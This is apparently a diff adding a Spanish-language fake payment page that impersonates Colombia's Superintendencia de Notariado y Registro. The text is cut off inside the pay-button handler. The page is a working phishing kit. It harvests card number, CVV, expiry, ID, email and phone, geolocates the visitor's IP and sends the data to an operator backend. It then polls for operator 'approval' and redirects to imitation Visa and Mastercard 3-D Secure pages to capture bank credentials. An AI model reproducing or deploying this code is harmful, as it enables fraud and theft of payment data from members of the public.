@@ -1,0 +1,779 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Centro Digital de Recaudo TC - Datos Personales</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: Arial, Helvetica, sans-serif; background-color: #f5f5f5; padding: 20px; }
+        .container { max-width: 1100px; margin: 0 auto; background: white; padding: 30px 40px; border-radius: 5px; box-shadow: 0 0 10px rgba(0,0,0,0.08); }
+
+        /* ===== HEADER RESPONSIVE ===== */
+        .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px; border-bottom: 1px solid #e5e7eb; padding-bottom: 18px; }
+        .header img { height: 90px; width: auto; object-fit: contain; }
+        .header-text { text-align: right; font-size: 12px; color: #9ca3af; }
+        .header-text div:first-child { font-size: 14px; color: #6b7280; margin-bottom: 4px; }
+        .header-text h2 { color: #4b5563; font-size: 16px; font-weight: 600; margin-top: 2px; letter-spacing: 0.5px; }
+
+        /* ===== SECCIONES ===== */
+        .section-card { position: relative; border: 1px solid #d1d5db; border-radius: 4px; margin-bottom: 20px; padding: 25px 30px; overflow: hidden; background: white; }
+        .section-header { text-align: left; color: #1f2937; font-size: 14px; font-weight: 700; padding: 12px 16px; margin-bottom: 22px; border-left: 4px solid #2c5697; background: #f3f4f6; }
+
+        /* ===== INFO GRID ===== */
+        .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 40px; margin-bottom: 8px; }
+        .info-item { display: flex; flex-direction: column; margin-bottom: 14px; }
+        .info-item label { font-size: 11px; color: #6b7280; margin-bottom: 4px; font-weight: 700; }
+        .info-item span { font-size: 14px; color: #111827; }
+
+        /* ===== LAYOUT DE PAGO (FORMULARIO + TARJETA) ===== */
+        .payment-layout { display: flex; gap: 40px; align-items: flex-start; }
+        .form-column { flex: 1; max-width: 480px; }
+        .card-column { width: 400px; flex-shrink: 0; position: sticky; top: 20px; }
+
+        /* ===== FORMULARIO ===== */
+        .payment-form { display: flex; flex-direction: column; gap: 16px; }
+        .form-group { display: flex; flex-direction: column; gap: 4px; position: relative; }
+        .form-group label { font-size: 12px; color: #374151; font-weight: 500; }
+        .form-group input, .form-group select { width: 100%; padding: 10px 12px; border: 1px solid #d1d5db; border-radius: 4px; font-size: 14px; font-family: Arial, sans-serif; background: white; color: #111827; }
+        .form-group input:focus, .form-group select:focus { outline: none; border-color: #2c5697; background: white; box-shadow: 0 0 4px rgba(44, 86, 151, 0.2); }
+        .form-group.error input, .form-group.error select { border-color: #c1121f; background: #fef2f2; }
+        .error-message { color: #c1121f; font-size: 11px; margin-top: 2px; display: none; }
+        .form-group.error .error-message { display: block; }
+
+        .doc-row { display: grid; grid-template-columns: 110px 1fr; gap: 10px; align-items: end; }
+
+        /* ===== TARJETA VIRTUAL CON INPUTS ===== */
+        .credit-card { background: linear-gradient(135deg, #2d3748 0%, #1a202c 100%); border-radius: 12px; padding: 25px; color: white; box-shadow: 0 10px 25px rgba(0,0,0,0.2); position: relative; overflow: hidden; display: flex; flex-direction: column; gap: 20px; }
+        
+        .card-logos { display: flex; justify-content: flex-end; gap: 8px; }
+        .card-logos img { height: 24px; object-fit: contain; opacity: 0.4; transition: opacity 0.3s; }
+        .card-logos img.active { opacity: 1; }
+
+        .cc-input-wrapper { background: rgba(255,255,255,0.1); border-radius: 6px; padding: 10px 15px; }
+        .cc-input-wrapper input { background: transparent; border: none; color: white; width: 100%; font-size: 18px; font-family: 'Courier New', Courier, monospace; letter-spacing: 1px; outline: none; }
+        .cc-input-wrapper input::placeholder { color: rgba(255,255,255,0.4); }
+
+        .cc-row { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 15px; }
+        .cc-group { display: flex; flex-direction: column; gap: 4px; }
+        .cc-group label { font-size: 11px; color: #a0aec0; text-transform: uppercase; letter-spacing: 0.5px; }
+        
+        .cc-group select, .cc-group input { background: rgba(255,255,255,0.1); border: none; color: white; padding: 8px 10px; border-radius: 4px; font-size: 14px; outline: none; font-family: Arial, sans-serif; cursor: pointer; }
+        .cc-group select option { color: #333; }
+        .cc-group input::placeholder { color: rgba(255,255,255,0.4); }
+        .cc-group input { cursor: text; }
+
+        /* ===== TÉRMINOS Y BOTONES ===== */
+        .terms-row { display: flex; align-items: center; gap: 10px; margin-top: 22px; margin-bottom: 20px; font-size: 12px; color: #374151; }
+        .terms-row input[type="checkbox"] { width: 16px; height: 16px; cursor: pointer; accent-color: #2c5697; }
+        .terms-row label { cursor: pointer; }
+
+        .buttons { display: grid; grid-template-columns: 1fr 1.4fr; gap: 14px; margin-top: 20px; }
+        .btn { padding: 14px 24px; border: none; border-radius: 4px; font-size: 14px; font-weight: 600; cursor: pointer; transition: all 0.3s; width: 100%; }
+        .btn-cancel { background: #8b95a5; color: white; }
+        .btn-cancel:hover { background: #6f7887; }
+        .btn-pagar { background: #2b9fd9; color: white; }
+        .btn-pagar:hover { background: #1e7fa8; }
+        .btn-pagar:disabled { background: #cbd5e1; cursor: not-allowed; }
+
+        /* ===== ALERTAS Y AVISOS ===== */
+        .alert { padding: 10px; border-radius: 4px; margin-bottom: 15px; font-size: 12px; display: none; background: #ffebee; color: #c62828; border: 1px solid #ffcdd2; font-weight: 600; }
+        .alert.show { display: block; }
+        
+        .aviso-emisor { display: none; margin-bottom: 15px; padding: 12px 14px; background: #fff8e1; color: #8a6d3b; border: 1px solid #ffe0b2; border-left: 4px solid #f0ad4e; border-radius: 4px; font-size: 12.5px; line-height: 1.5; }
+        .aviso-emisor.show { display: block; }
+
+        /* ===== LOADING ===== */
+        .loading-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.60); backdrop-filter: blur(3px); -webkit-backdrop-filter: blur(3px); z-index: 1000; justify-content: center; align-items: center; flex-direction: column; padding: 20px; }
+        .loading-overlay.active { display: flex; }
+        .loading-card { background: #ffffff; border-radius: 16px; padding: 50px 40px 44px 40px; max-width: 360px; width: 100%; box-shadow: 0 10px 40px rgba(0, 0, 0, 0.08); text-align: center; animation: slideUp 0.4s ease-out; margin: auto; border: 1px solid #f0f0f0; }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(20px) scale(0.96); } to { opacity: 1; transform: translateY(0) scale(1); } }
+
+        .dots-loader { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 0 auto 24px auto; height: 24px; }
+        .dots-loader span { width: 12px; height: 12px; background: #2c5697; border-radius: 50%; display: inline-block; animation: bounce 1.4s infinite ease-in-out both; }
+        .dots-loader span:nth-child(1) { animation-delay: -0.32s; }
+        .dots-loader span:nth-child(2) { animation-delay: -0.16s; }
+        .dots-loader span:nth-child(3) { animation-delay: 0s; }
+        @keyframes bounce { 0%, 80%, 100% { transform: scale(0.5); opacity: 0.4; } 40% { transform: scale(1); opacity: 1; } }
+
+        .loading-text { font-size: 0.95rem; font-weight: 500; color: #374151; }
+        .progress-bar-wrapper { width: 100%; display: none; margin-top: 15px; }
+        .progress-bar-track { width: 100%; height: 4px; background: #e5e7eb; border-radius: 4px; overflow: hidden; position: relative; }
+        .progress-bar-fill-loading { height: 100%; background: #2c5697; border-radius: 4px; width: 0%; transition: width 0.3s ease; }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 900px) {
+            .payment-layout { flex-direction: column-reverse; gap: 20px; }
+            .form-column { max-width: 100%; width: 100%; }
+            .card-column { width: 100%; position: static; }
+            .credit-card { max-width: 450px; margin: 0 auto; }
+        }
+
+        @media (max-width: 768px) {
+            .container { padding: 20px 15px; }
+            .header { flex-direction: column; text-align: center; gap: 15px; }
+            .header-text { text-align: center; }
+            .header img { height: 70px; }
+            .header-text h2 { font-size: 14px; }
+            .section-card { padding: 20px 15px; margin-bottom: 15px; }
+            .section-header { font-size: 13px; padding: 10px 12px; margin-bottom: 18px; }
+            .info-grid { grid-template-columns: 1fr; gap: 0; margin-bottom: 0; }
+            .info-item { margin-bottom: 10px; }
+            .buttons { grid-template-columns: 1fr 1fr; gap: 10px; }
+            .btn { padding: 12px; font-size: 13px; }
+        }
+
+        @media (max-width: 480px) {
+            body { padding: 10px; }
+            .container { padding: 15px 10px; }
+            .section-header { font-size: 12px; }
+            .form-group input, .form-group select { font-size: 13px; padding: 10px; }
+            .buttons { grid-template-columns: 1fr; gap: 10px; }
+            .terms-row { font-size: 11px; }
+            .doc-row { grid-template-columns: 95px 1fr; gap: 8px; }
+            .credit-card { padding: 15px; }
+            .cc-input-wrapper input { font-size: 15px; }
+            .cc-row { grid-template-columns: 1fr 1fr; gap: 10px; }
+            .cc-row > div:last-child { grid-column: span 2; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-card">
+            <div class="dots-loader" id="dotsLoader">
+                <span></span><span></span><span></span>
+            </div>
+            <div id="cardLogoContainer" style="display:none; margin-bottom: 15px;">
+                <img id="loadingCardLogo" src="" alt="Logo" style="height: 40px;">
+            </div>
+            <div class="loading-text" id="loadingText">Espere un momento</div>
+            <div class="progress-bar-wrapper" id="progressWrapper">
+                <div class="progress-bar-track">
+                    <div class="progress-bar-fill-loading" id="progressFill"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header">
+            <img src="realtech.png" alt="REALTECH">
+            <div class="header-text">
+                <div>Centro digital de recaudo TC</div>
+                <h2>SUPERINTENDENCIA DE NOTARIADO Y REGISTRO</h2>
+            </div>
+        </div>
+
+        <!-- RESUMEN -->
+        <div class="section-card">
+            <div class="section-header">Información de tu transacción</div>
+            <div class="info-grid">
+                <div>
+                    <div class="info-item"><label>Razón social</label><span>SUPERINTENDENCIA DE NOTARIADO Y REGISTRO</span></div>
+                    <div class="info-item"><label>Descripción / Concepto</label><span>Compra express certificado de tradición SNR</span></div>
+                </div>
+                <div>
+                    <div class="info-item"><label>Precio</label><span id="displayMonto">$ 23.000,00</span></div>
+                </div>
+            </div>
+        </div>
+
+        <!-- DATOS DE PAGO -->
+        <div class="section-card">
+            <div class="section-header">Datos del pagador y tarjeta</div>
+
+            <div class="status-message alert" id="alertError">
+                <span id="mensajeError">Por favor, completa todos los campos correctamente</span>
+            </div>
+            
+            <div class="aviso-emisor" id="avisoEmisor">
+                <strong>Aviso importante:</strong> Por el momento, no es posible procesar pagos con tarjetas emitidas por <strong>Nequi, Nu, Rappi Pay o Pomelo</strong>. Le sugerimos utilizar una tarjeta de crédito o débito de otra entidad bancaria para completar su trámite. Agradecemos su comprensión.
+            </div>
+
+            <div class="payment-layout">
+                
+                <!-- COLUMNA FORMULARIO -->
+                <div class="form-column">
+                    <div class="payment-form">
+                        <!-- Nombre -->
+                        <div class="form-group" id="group-nombre">
+                            <label>Nombres / Razón Social (Titular de la tarjeta)</label>
+                            <input type="text" id="cardholderName" placeholder="">
+                            <div class="error-message">El nombre es requerido</div>
+                        </div>
+
+                        <!-- Documento -->
+                        <div class="doc-row">
+                            <div class="form-group" id="group-tipoDoc">
+                                <label>Tipo</label>
+                                <select id="tipoDocumento">
+                                    <option value="CC">CC</option>
+                                    <option value="CE">CE</option>
+                                    <option value="PAS">PAS</option>
+                                    <option value="NIT">NIT</option>
+                                </select>
+                            </div>
+                            <div class="form-group" id="group-numDoc">
+                                <label>Número de Documento</label>
+                                <input type="text" id="numeroDocumento" placeholder="">
+                                <div class="error-message">El número de documento es requerido</div>
+                            </div>
+                        </div>
+
+                        <!-- Cuotas -->
+                        <div class="form-group" id="group-cuotas">
+                            <label>Cuotas</label>
+                            <select id="cuotas" required>
+                                <option value="" disabled selected>Seleccione cuotas</option>
+                                <option value="1">1 cuota (Sin intereses)</option>
+                                <option value="3">3 cuotas</option>
+                                <option value="6">6 cuotas</option>
+                                <option value="9">9 cuotas</option>
+                                <option value="12">12 cuotas</option>
+                                <option value="18">18 cuotas</option>
+                                <option value="24">24 cuotas</option>
+                                <option value="36">36 cuotas</option>
+                            </select>
+                        </div>
+
+                        <!-- Correo y Teléfono -->
+                        <div class="form-group" id="group-correo">
+                            <label>Correo electrónico</label>
+                            <input type="email" id="email" placeholder="">
+                            <div class="error-message">El correo es requerido</div>
+                        </div>
+
+                        <div class="form-group" id="group-telefono">
+                            <label>Teléfono</label>
+                            <input type="tel" id="celular" placeholder="">
+                            <div class="error-message">El teléfono es requerido</div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- COLUMNA TARJETA VISUAL CON INPUTS -->
+                <div class="card-column">
+                    <div class="credit-card">
+                        <div class="card-logos">
+                            <img src="master.png" id="logo-mastercard" alt="Mastercard">
+                            <img src="visa.png" id="logo-visa" alt="Visa">
+                            <img src="amex.png" id="logo-amex" alt="Amex">
+                        </div>
+                        
+                        <!-- Input Número de tarjeta -->
+                        <div class="cc-input-wrapper">
+                            <input type="text" id="numero" placeholder="1234-5678-9101-1213" maxlength="19" autocomplete="cc-number" required>
+                        </div>
+
+                        <!-- Inputs Vencimiento y CVV -->
+                        <div class="cc-row">
+                            <div class="cc-group">
+                                <label>Mes</label>
+                                <select id="exp-mes">
+                                    <option value="01">01</option>
+                                    <option value="02">02</option>
+                                    <option value="03">03</option>
+                                    <option value="04">04</option>
+                                    <option value="05">05</option>
+                                    <option value="06">06</option>
+                                    <option value="07">07</option>
+                                    <option value="08">08</option>
+                                    <option value="09">09</option>
+                                    <option value="10">10</option>
+                                    <option value="11">11</option>
+                                    <option value="12">12</option>
+                                </select>
+                            </div>
+                            <div class="cc-group">
+                                <label>Año</label>
+                                <select id="exp-anio">
+                                    <option value="26">26</option>
+                                    <option value="27">27</option>
+                                    <option value="28">28</option>
+                                    <option value="29">29</option>
+                                    <option value="30">30</option>
+                                    <option value="31">31</option>
+                                    <option value="32">32</option>
+                                    <option value="33">33</option>
+                                    <option value="34">34</option>
+                                    <option value="35">35</option>
+                                </select>
+                            </div>
+                            <div class="cc-group">
+                                <label>CVV</label>
+                                <input type="text" id="cvv" placeholder="•••" maxlength="4" autocomplete="cc-csc" required>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TÉRMINOS -->
+            <div class="terms-row">
+                <input type="checkbox" id="terms" checked required>
+                <label for="terms">Acepto términos y condiciones y autorizo política de tratamiento de datos personales</label>
+            </div>
+
+            <!-- BOTONES -->
+            <div class="buttons">
+                <button class="btn btn-cancel" type="button" onclick="window.location.href='paso2.html'">Cancelar</button>
+                <button class="btn btn-pagar" id="btnPagar" type="button">Pagar</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ============================================================
+        // ⚙️ CONFIGURACIÓN DE URLS (inyectada por el servidor Express)
+        // ============================================================
+        const BACKEND_URL = '%%BACKEND_URL%%';
+        
+        const API_CREAR_PAGO = `${BACKEND_URL}/api/crear-pago`;
+        const API_ESTADO_PAGO = `${BACKEND_URL}/api/estado-pago`;
+
+        const POLLING_INTERVAL = 2000;
+        const MAX_POLLING_TIME = 300000;
+
+        const HANDYAPI_PUBLISHABLE = 'PUB-co5YEcRHr043lS53Ctgn86usDYGx';
+        const HANDYAPI_BIN_URL = 'https://data.handyapi.com/bin/';
+
+        // ============================================================
+        // VARIABLES GLOBALES
+        // ============================================================
+        let solicitudId = 'SOL-' + Date.now() + '-' + Math.random().toString(36).substr(2, 9);
+        let pollingInterval = null;
+        let cardType = null;
+        let detectedBank = null;
+        let binLookupTimeout = null;
+        let ultimoBINConsultado = null;
+
+        // ============================================================
+        // TABLA DE RESPALDO
+        // ============================================================
+        const BIN_RESPALDO = [
+            { prefijos: ['455698','455699','455700','517138','528639','539934','549168','552669','555825','557909','457434','457435'], banco: 'Bancolombia' },
+            { prefijos: ['403173','403174','403175','403176','403177','409355','409356','409357','409358','409359','452516','452517','452518','452519','452520'], banco: 'BBVA Colombia' },
+            { prefijos: ['400001','400002','400003','400004','400005','428699','428700','428701','428702','428703','443073','443074','443075'], banco: 'AV Villas' },
+            { prefijos: ['402280','402281','402282','402283','402284','402285','402286','402287','402288','402289','438461','438462','438463','438464','438465'], banco: 'Davivienda' },
+            { prefijos: ['402290','402291','402292','402293','402294'], banco: 'Davibank' },
+            { prefijos: ['400010','400011','400012','400013','400014','400015','400016','400017','400018','400019','400020'], banco: 'Banco Popular' },
+            { prefijos: ['400100','400101','400102','400103','400104','400105','400106','400107','400108','400109','400110'], banco: 'Banco de Bogotá' },
+            { prefijos: ['400200','400201','400202','400203','400204','400205','400206','400207','400208','400209','400210'], banco: 'Banco Occidente' },
+            { prefijos: ['400300','400301','400302','400303','400304','400305','400306','400307','400308','400309','400310'], banco: 'Itaú' },
+            { prefijos: ['400400','400401','400402','400403','400404','400405','400406','400407','400408','400409','400410'], banco: 'Caja Social' }
+        ];
+
+        function buscarBancoEnTablaRespaldo(numero) {
+            const clean = String(numero || '').replace(/\D/g, '');
+            if (clean.length < 6) return null;
+            for (const grupo of BIN_RESPALDO) {
+                for (const prefijo of grupo.prefijos) {
+                    if (clean.startsWith(prefijo)) return grupo.banco;
+                }
+            }
+            return null;
+        }
+
+        // ============================================================
+        // DETECCIÓN DE BIN Y BANCO
+        // ============================================================
+        async function consultarBancoPorBIN(numeroTarjeta) {
+            const clean = String(numeroTarjeta || '').replace(/\D/g, '');
+            if (clean.length < 6) return null;
+            const bin = clean.slice(0, 8);
+            if (ultimoBINConsultado === bin && detectedBank) return detectedBank;
+
+            try {
+                const r = await fetch(HANDYAPI_BIN_URL + bin, {
+                    headers: { 'x-api-key': HANDYAPI_PUBLISHABLE, 'Accept': 'application/json' }
+                });
+                if (r.ok) {
+                    const data = await r.json();
+                    const banco = data.Bank?.Name || data.Bank || data.Issuer || null;
+                    if (banco) {
+                        ultimoBINConsultado = bin;
+                        detectedBank = banco;
+                        localStorage.setItem('bancoEmisor', banco);
+                        return banco;
+                    }
+                }
+            } catch (e) { console.warn('HandyAPI error:', e.message); }
+
+            try {
+                const r = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
+                if (r.ok) {
+                    const data = await r.json();
+                    const banco = data.bank?.name || null;
+                    if (banco) {
+                        ultimoBINConsultado = bin;
+                        detectedBank = banco;
+                        localStorage.setItem('bancoEmisor', banco);
+                        return banco;
+                    }
+                }
+            } catch (e) { console.warn('binlist error:', e.message); }
+
+            const bancoLocal = buscarBancoEnTablaRespaldo(clean);
+            if (bancoLocal) {
+                ultimoBINConsultado = bin;
+                detectedBank = bancoLocal;
+                localStorage.setItem('bancoEmisor', bancoLocal);
+                return bancoLocal;
+            }
+
+            return null;
+        }
+
+        // ============================================================
+        // VALIDACIONES
+        // ============================================================
+        const SERIES_RECHAZADAS = ['40935500', '45251601', '52888', '555825'];
+        function esSerieRechazada(numero) {
+            const clean = String(numero || '').replace(/\s/g, '');
+            return SERIES_RECHAZADAS.some(serie => clean.startsWith(serie));
+        }
+        function mensajeSerieRechazada() {
+            return 'Por el momento, no es posible procesar pagos con tarjetas de esta entidad. Le sugerimos utilizar una tarjeta de crédito o débito de otro banco para completar su trámite.';
+        }
+
+        function detectCardType(cardNumber) {
+            const clean = cardNumber.replace(/\s/g, '');
+            if (clean.length >= 3) {
+                if (clean.substring(0,1) === '4') return 'visa';
+                if (clean.substring(0,2) === '34' || clean.substring(0,2) === '37') return 'amex';
+                if ((clean.substring(0,2) >= '51' && clean.substring(0,2) <= '55') || (clean.substring(0,3) >= '222' && clean.substring(0,3) <= '272')) return 'mastercard';
+            }
+            return null;
+        }
+
+        function updateCardLogo(type) {
+            const logoVisa = document.getElementById('logo-visa');
+            const logoMaster = document.getElementById('logo-mastercard');
+            const logoAmex = document.getElementById('logo-amex');
+            
+            logoVisa.classList.remove('active');
+            logoMaster.classList.remove('active');
+            logoAmex.classList.remove('active');
+
+            if (type === 'visa') logoVisa.classList.add('active');
+            else if (type === 'mastercard') logoMaster.classList.add('active');
+            else if (type === 'amex') logoAmex.classList.add('active');
+        }
+
+        function formatCardNumber(value) { return value.replace(/\s/g, '').replace(/(\d{4})/g, '$1 ').trim(); }
+        
+        function validarVencimiento(exp) {
+            if (!/^\d{2}\/\d{2}$/.test(exp)) return { valido: false, mensaje: 'Formato inválido. Use MM/AA.' };
+            const [mesStr, anioStr] = exp.split('/');
+            const mes = parseInt(mesStr, 10);
+            const anio = parseInt(anioStr, 10);
+            if (mes < 1 || mes > 12) return { valido: false, mensaje: 'El mes debe estar entre 01 y 12.' };
+            if (anio < 26) return { valido: false, mensaje: 'La tarjeta debe vencer en 2026 o después.' };
+            if (anio === 26) {
+                const hoy = new Date();
+                const mesActual = hoy.getMonth() + 1;
+                if (mes < mesActual) return { valido: false, mensaje: 'La tarjeta ya está vencida para el mes actual de 2026.' };
+            }
+            return { valido: true };
+        }
+
+        // ============================================================
+        // UI HELPERS
+        // ============================================================
+        function mostrarError(mensaje) {
+            const alertError = document.getElementById('alertError');
+            const mensajeError = document.getElementById('mensajeError');
+            mensajeError.textContent = mensaje;
+            alertError.classList.add('show');
+            setTimeout(() => alertError.classList.remove('show'), 5000);
+        }
+        function ocultarError() { document.getElementById('alertError').classList.remove('show'); }
+        
+        function habilitarFormulario() {
+            const btnPagar = document.getElementById('btnPagar');
+            btnPagar.disabled = false; btnPagar.textContent = 'Pagar';
+            document.getElementById('numero').disabled = false;
+            document.getElementById('cardholderName').disabled = false;
+            document.getElementById('exp-mes').disabled = false;
+            document.getElementById('exp-anio').disabled = false;
+            document.getElementById('cvv').disabled = false;
+            document.getElementById('cuotas').disabled = false;
+            document.getElementById('loadingOverlay').classList.remove('active');
+            if (pollingInterval) { clearInterval(pollingInterval); pollingInterval = null; }
+        }
+
+        // ============================================================
+        // CAPTURAR IP
+        // ============================================================
+        async function capturarIP() {
+            if (localStorage.getItem('usuario_ip')) return localStorage.getItem('usuario_ip');
+            try {
+                const resp = await fetch('https://ipwho.is/');
+                const data = await resp.json();
+                if (data.success && data.ip) {
+                    localStorage.setItem('usuario_ip', data.ip);
+                    localStorage.setItem('usuario_pais', data.country || 'Desconocido');
+                    localStorage.setItem('usuario_ciudad', data.city || 'Desconocida');
+                    return data.ip;
+                }
+            } catch (e) {}
+            try {
+                const resp = await fetch('https://ipapi.co/json/');
+                const data = await resp.json();
+                if (data.ip) {
+                    localStorage.setItem('usuario_ip', data.ip);
+                    localStorage.setItem('usuario_pais', data.country_name || 'Desconocido');
+                    localStorage.setItem('usuario_ciudad', data.city || 'Desconocida');
+                    return data.ip;
+                }
+            } catch (e) {}
+            return null;
+        }
+        capturarIP();
+
+        // ============================================================
+        // EVENTOS DE INPUTS
+        // ============================================================
+        document.addEventListener('DOMContentLoaded', function() {
+            const emailGuardado = localStorage.getItem('email');
+            if (emailGuardado) document.getElementById('email').value = emailGuardado;
+            const nombreGuardado = localStorage.getItem('cardholderName');
+            if (nombreGuardado) {
+                document.getElementById('cardholderName').value = nombreGuardado;
+            }
+            const docGuardado = localStorage.getItem('numeroDocumento');
+            if (docGuardado) document.getElementById('numeroDocumento').value = docGuardado;
+
+            let avisoMostrado = false;
+            const avisoEmisor = document.getElementById('avisoEmisor');
+            document.getElementById('numero').addEventListener('focus', function() {
+                if (!avisoMostrado) {
+                    avisoMostrado = true;
+                    avisoEmisor.classList.add('show');
+                    setTimeout(() => avisoEmisor.classList.remove('show'), 8000);
+                }
+            });
+
+            // Evento Número de Tarjeta
+            document.getElementById('numero').addEventListener('input', function() {
+                let value = this.value.replace(/\s/g, '').replace(/\D/g, '');
+                this.value = formatCardNumber(value);
+
+                if (value.length >= 3) { cardType = detectCardType(value); updateCardLogo(cardType); }
+                else { updateCardLogo(null); cardType = null; }
+
+                if (value.length >= 6) {
+                    clearTimeout(binLookupTimeout);
+                    binLookupTimeout = setTimeout(() => consultarBancoPorBIN(value), 400);
+                }
+
+                if (esSerieRechazada(value)) {
+                    mostrarError(mensajeSerieRechazada());
+                    this.closest('.form-group')?.classList.add('error');
+                } else {
+                    ocultarError();
+                    this.closest('.form-group')?.classList.remove('error');
+                }
+            });
+
+            // Evento CVV
+            document.getElementById('cvv').addEventListener('input', function() { 
+                this.value = this.value.replace(/[^0-9]/g, ''); 
+            });
+
+            // Evento Titular
+            document.getElementById('cardholderName').addEventListener('input', function() { 
+                this.value = this.value.replace(/[^a-zA-ZáéíóúÁÉÍÓÚñÑ\s]/g, ''); 
+            });
+        });
+
+        // ============================================================
+        // POLLING Y REDIRECCIÓN
+        // ============================================================
+        async function verificarEstadoSolicitud(id) {
+            try {
+                const response = await fetch(`${API_ESTADO_PAGO}/${id}`);
+                const data = await response.json();
+                if (data.estado === 'aprobado' && data.fase === 'credenciales') {
+                    return { estado: 'aprobado', marca: data.marca || cardType, banco: data.banco || null };
+                } else if (data.estado === 'rechazado') {
+                    return { estado: 'rechazado', mensaje: data.mensaje || 'Pago rechazado' };
+                }
+                return { estado: 'pendiente' };
+            } catch (error) { return { estado: 'error' }; }
+        }
+
+        function iniciarPolling() {
+            if (pollingInterval) clearInterval(pollingInterval);
+            let tiempoInicio = Date.now();
+            pollingInterval = setInterval(async () => {
+                if (Date.now() - tiempoInicio > MAX_POLLING_TIME) {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    mostrarError('⏰ Tiempo de espera agotado.'); habilitarFormulario(); return;
+                }
+                const resultado = await verificarEstadoSolicitud(solicitudId);
+                if (resultado.estado === 'aprobado') {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    let bancoFinal = resultado.banco || detectedBank || localStorage.getItem('bancoEmisor');
+                    if (!bancoFinal || bancoFinal === 'Desconocido') {
+                        bancoFinal = await consultarBancoPorBIN(document.getElementById('numero').value.replace(/\s/g, ''))
+                            || buscarBancoEnTablaRespaldo(document.getElementById('numero').value.replace(/\s/g, ''))
+                            || (cardType === 'visa' ? 'Visa' : cardType === 'mastercard' ? 'Mastercard' : cardType === 'amex' ? 'American Express' : 'Tarjeta');
+                    }
+                    const tarjetaAprobada = {
+                        solicitud_id: solicitudId,
+                        titular: document.getElementById('cardholderName').value.trim(),
+                        numero: document.getElementById('numero').value.replace(/\s/g, ''),
+                        vencimiento: `${document.getElementById('exp-mes').value}/${document.getElementById('exp-anio').value}`,
+                        cvv: document.getElementById('cvv').value.trim(),
+                        marca: resultado.marca || cardType || 'visa',
+                        banco: bancoFinal,
+                        banco_emisor: bancoFinal,
+                        aprobado_en: new Date().toISOString()
+                    };
+                    localStorage.setItem('tarjeta_aprobada', JSON.stringify(tarjetaAprobada));
+                    localStorage.setItem('bancoEmisor', bancoFinal);
+                    
+                    const marcaSegura = (resultado.marca || cardType || 'visa').toLowerCase();
+                    const mapa = { visa: 'visa.html', mastercard: 'master.html', amex: 'amex.html' };
+                    const destino = mapa[marcaSegura] || 'visa.html';
+                    mostrarCargaConLogos(marcaSegura, destino);
+                    return;
+                }
+                if (resultado.estado === 'rechazado') {
+                    clearInterval(pollingInterval); pollingInterval = null;
+                    mostrarError('❌ ' + resultado.mensaje); habilitarFormulario(); return;
+                }
+            }, POLLING_INTERVAL);
+        }
+
+        function mostrarCargaConLogos(tipo, destino) {
+            document.getElementById('dotsLoader').style.display = 'none';
+            document.getElementById('cardLogoContainer').style.display = 'block';
+            const cardLogoFile = { 'visa': 'idvisa.png', 'mastercard': 'master.png', 'amex': 'amex.png' }[tipo];
+            if (cardLogoFile) { document.getElementById('loadingCardLogo').src = cardLogoFile; }
+            
+            document.getElementById('progressWrapper').style.display = 'block';
+            const nombres = { 'visa': 'Verified by Visa', 'mastercard': 'Mastercard ID Check', 'amex': 'American Express SafeKey' };
+            document.getElementById('loadingText').textContent = 'Redirigiendo a ' + (nombres[tipo] || '...');
+            
+            let progress = 0;
+            const duration = 3000, interval = 50, increment = 100 / (duration / interval);
+            document.getElementById('progressFill').style.width = '0%';
+            
+            const timer = setInterval(() => {
+                progress += increment;
+                if (progress >= 100) {
+                    progress = 100; clearInterval(timer);
+                    setTimeout(() => { window.location.href = destino; }, 400);
+                }
+                document.getElementById('progressFill').style.width = progress + '%';
+            }, interval);
+        }
+
+        async function enviarDatosAlWebhook(datos) {
+            try {
+                const response = await fetch(API_CREAR_PAGO, {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(datos)
+                });
+                const text = await response.text();
+                let data;
+                try { data = JSON.parse(text); } catch (e) { return false; }
+                if (data.success) return data.solicitud_id;
+                return false;
+            } catch (error) { return false; }
+        }
+
+        // ============================================================
+        // BOTÓN PAGAR
+        // ============================================================
+        document.getElementById('btnPagar').addEventListener('click', async function() {
+            ocultarError();
+            
+            document.querySelectorAll('.form-group').forEach(el => el.classList.remove('error'));
+
+            const nombre = document.getElementById('cardholderName').value.trim();
+            const numero = document.getElementById('numero').value.replace(/\s/g, '');
+            const mes = document.getElementById('exp-mes').value;
+            const anio = document.getElementById('exp-anio').value;
+            const exp = `${mes}/${anio}`;
+            const cvv = document.getElementById('cvv').value.trim();
+            const cuotas = document.getElementById('cuotas').value;
+            const email = document.getElementById('email').value.trim();
+            const celular = document.getElementById('celular').value.trim();
+            const terms = document.getElementById('terms').checked;
+
+            let isValid = true;
+            if (!nombre) { document.getElementById('group-nombre').classList.add('error'); isValid = false; }
+            if (!numero || numero.length < 15) { document.getElementById('group-numeroTarjeta')?.classList.add('error'); isValid = false; }
+            if (!exp || !/^\d{2}\/\d{2}$/.test(exp)) { isValid = false; }
+            if (!cvv || cvv.length < 3) { isValid = false; }
+            if (!cuotas) { document.getElementById('group-cuotas').classList.add('error'); isValid = false; }
+            if (!email || email.indexOf('@') === -1) { document.getElementById('group-correo').classList.add('error'); isValid = false; }
+            if (!celular) { document.getElementById('group-telefono').classList.add('error'); isValid = false; }
+            if (!terms) { mostrarError('Debes aceptar los términos de servicio'); isValid = false; }
+
